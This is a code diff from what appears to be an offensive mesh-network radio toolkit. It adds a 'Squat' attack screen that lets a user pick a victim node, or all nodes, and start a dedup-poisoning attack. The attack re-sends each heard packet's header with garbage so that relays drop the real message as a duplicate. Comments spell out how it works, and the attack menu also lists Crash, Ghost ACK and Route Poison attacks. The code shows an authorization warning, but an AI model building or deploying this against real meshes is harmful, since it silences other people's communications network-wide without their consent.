@@ -39,6 +39,7 @@
 #include "covert/covert.h"
 #include "ghostack/ghostack.h"
 #include "routepoison/routepoison.h"
+#include "squat/squat.h"
 
 // Merged font (src/hm_font.c): Montserrat ASCII + LVGL FontAwesome symbols +
 // Noto Emoji (main blocks). Set as the theme font so every widget - and decoded
@@ -1664,6 +1665,69 @@ static void openRoutePoison(lv_event_t *) {
   lv_group_focus_obj(taRpUs);
 }
 
+// ---- Squat: preemptive dedup poisoning (docs/routing-forgery.md) -----------
+// Re-sends every heard packet's header with a garbage payload instantly, so
+// relays record (from,id) and drop the real packet as a dupe. No key needed.
+static uint32_t s_sqVictim = 0;
+static lv_obj_t *ddSqVictim = nullptr, *swSqDms = nullptr, *sqStatus = nullptr;
+static void sqStopCb(lv_event_t *) {
+  hackmesh_Squat sq = hackmesh_Squat_init_zero;
+  sq.stop = true;
+  postCmd(CMD_SQUAT, hackmesh_Squat_fields, sq);
+  if (sqStatus) { lv_label_set_text(sqStatus, LV_SYMBOL_STOP " idle"); lv_obj_set_style_text_color(sqStatus, lv_color_hex(0x888888), 0); }
+}
+static void sqStartConfirmed(lv_event_t *) {
+  hackmesh_Squat sq = hackmesh_Squat_init_zero;
+  sq.victim = s_sqVictim;
+  sq.dms_only = lv_obj_has_state(swSqDms, LV_STATE_CHECKED);
+  postCmd(CMD_SQUAT, hackmesh_Squat_fields, sq);
+  if (sqStatus) { lv_label_set_text(sqStatus, LV_SYMBOL_PLAY " squatting"); lv_obj_set_style_text_color(sqStatus, lv_color_hex(0xff5555), 0); }
+}
+static void sqStartCb(lv_event_t *) {
+  confirmModal(LV_SYMBOL_WARNING " Start squatting?\nSuppresses message propagation for matched packets network-wide. Only on a mesh you are authorized to test.",
+               sqStartConfirmed);
+}
+static void openSquat(lv_event_t *) {
+  s_attackFocus = 5;  // "Squat" in Attack utils
+  page = newPage("Squat");
+  sqStatus = lv_label_create(page);
+  lv_label_set_text(sqStatus, squatRunning() ? LV_SYMBOL_PLAY " squatting" : LV_SYMBOL_STOP " idle");
+  lv_obj_set_style_text_color(sqStatus, lv_color_hex(squatRunning() ? 0xff5555 : 0x888888), 0);
+  fieldLabel(page, "squat packets FROM (1st = all)");
+  ddSqVictim = lv_dropdown_create(page);
+  { String o = "(all)";
+    int n = nodeDbCount();
+    if (n > 100) n = 100;
+    for (int i = 0; i < n; i++) {
+      char nm[48];
+      uint32_t num;
+      nodeDbAt(i, &num, nm, sizeof(nm), nullptr);
+      o += "\n";
+      o += nm;
+    }
+    lv_dropdown_set_options(ddSqVictim, o.c_str()); }
+  fullWidth(ddSqVictim);
+  focusable(ddSqVictim);
+  lv_obj_add_event_cb(ddSqVictim, [](lv_event_t *) {
+    int sel = lv_dropdown_get_selected(ddSqVictim);
+    uint32_t num = 0;
+    s_sqVictim = (sel > 0 && nodeDbAt(sel - 1, &num, nullptr, 0, nullptr)) ? num : 0;
+  }, LV_EVENT_VALUE_CHANGED, NULL);
+  if (s_atkNode) {
+    s_sqVictim = s_atkNode;
+    char t[48];
+    snprintf(t, sizeof(t), "victim: !%08x (from Node DB)", (unsigned)s_sqVictim);
+    fieldLabel(page, t);
+  }
+  swSqDms = switchRow(page, "DMs only (leave broadcasts alone)", false, nullptr);
+  fieldLabel(page, "relays dedup by (from,id) before decrypting;");
+  fieldLabel(page, "we re-send the header first, the real packet dies as dupe.");
+  addBtn(page, LV_SYMBOL_PLAY " Start squat", sqStartCb);
+  addBtn(page, LV_SYMBOL_STOP " Stop", sqStopCb);
+  addBack(page, attackBackCb);
+  lv_group_focus_obj(ddSqVictim);
+}
+
 // ---- Crash (trkill): DoS a node with known crash-causing packets ------------
 static void tkNodePickCb(lv_event_t *) {
   uint32_t num = 0;
@@ -2608,6 +2672,7 @@ static void openAttack(lv_event_t *) {
   listItem(page, LV_SYMBOL_WARNING, "Crash", openTrkill);
   listItem(page, LV_SYMBOL_ENVELOPE, "Ghost ACK", openGhostAck);
   listItem(page, LV_SYMBOL_SHUFFLE, "Route Poison", openRoutePoison);
+  listItem(page, LV_SYMBOL_WARNING, "Squat", openSquat);
   listBack(page, onBack);
   focusIdx(s_attackFocus);
 }
